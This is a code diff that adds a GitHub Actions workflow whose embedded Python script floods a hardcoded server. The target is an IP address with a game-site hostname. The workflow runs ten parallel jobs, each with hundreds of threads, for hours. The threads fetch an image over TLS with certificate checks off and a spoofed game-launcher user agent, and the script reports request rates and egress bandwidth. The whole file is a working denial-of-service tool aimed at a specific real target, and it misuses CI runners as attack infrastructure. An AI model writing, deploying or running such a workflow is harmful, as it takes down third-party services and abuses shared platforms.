@@ -1,0 +1,84 @@
+name: rf4-band
+
+on:
+  workflow_dispatch:
+    inputs:
+      hours:
+        description: "hours"
+        default: "6"
+      threads:
+        description: "threads per job"
+        default: "384"
+
+jobs:
+  load:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
+    steps:
+      - name: run
+        env:
+          HOURS: ${{ github.event.inputs.hours }}
+          THREADS: ${{ github.event.inputs.threads }}
+          TARGET: "34.92.105.115"
+          SNI: "game.yflnas.cn"
+        run: |
+          python3 - <<'PY'
+          import os, socket, ssl, time, threading
+
+          TARGET = os.environ["TARGET"]
+          SNI = os.environ["SNI"]
+          HOURS = float(os.environ["HOURS"])
+          N = int(os.environ["THREADS"])
+          PATH = "/yfl/v1/avatar/1.png"
+
+          ctx = ssl.create_default_context()
+          ctx.check_hostname = False
+          ctx.verify_mode = ssl.CERT_NONE
+
+          req = ("GET " + PATH + " HTTP/1.1\r\nHost: " + SNI +
+                 "\r\nUser-Agent: RF4Launcher/2.12.4\r\n"
+                 "Accept: image/png\r\nConnection: close\r\n\r\n").encode()
+
+          end = time.time() + HOURS * 3600
+          lock = threading.Lock()
+          stat = {"ok": 0, "fail": 0, "bytes": 0}
+
+          def worker():
+              while time.time() < end:
+                  try:
+                      raw = socket.create_connection((TARGET, 443), timeout=8)
+                      s = ctx.wrap_socket(raw, server_hostname=SNI)
+                      s.sendall(req)
+                      n = 0
+                      while True:
+                          d = s.recv(16384)
+                          if not d:
+                              break
+                          n += len(d)
+                      s.close()
+                      with lock:
+                          stat["ok"] += 1
+                          stat["bytes"] += n
+                  except Exception:
+                      with lock:
+                          stat["fail"] += 1
+                      time.sleep(0.05)
+
+          ts = [threading.Thread(target=worker, daemon=True) for _ in range(N)]
+          for t in ts:
+              t.start()
+          last_o = last_b = 0
+          while time.time() < end:
+              time.sleep(10)
+              with lock:
+                  o, f, b = stat["ok"], stat["fail"], stat["bytes"]
+              rate = (o - last_o) / 10.0
+              mbps = (b - last_b) * 8 / 10.0 / 1e6
+              last_o, last_b = o, b
+              print(f"ok={o} fail={f} rate={rate:.0f}/s egress={mbps:.0f}Mbps", flush=True)
+          print(f"done ok={stat['ok']} fail={stat['fail']} bytes={stat['bytes']}")
+          PY
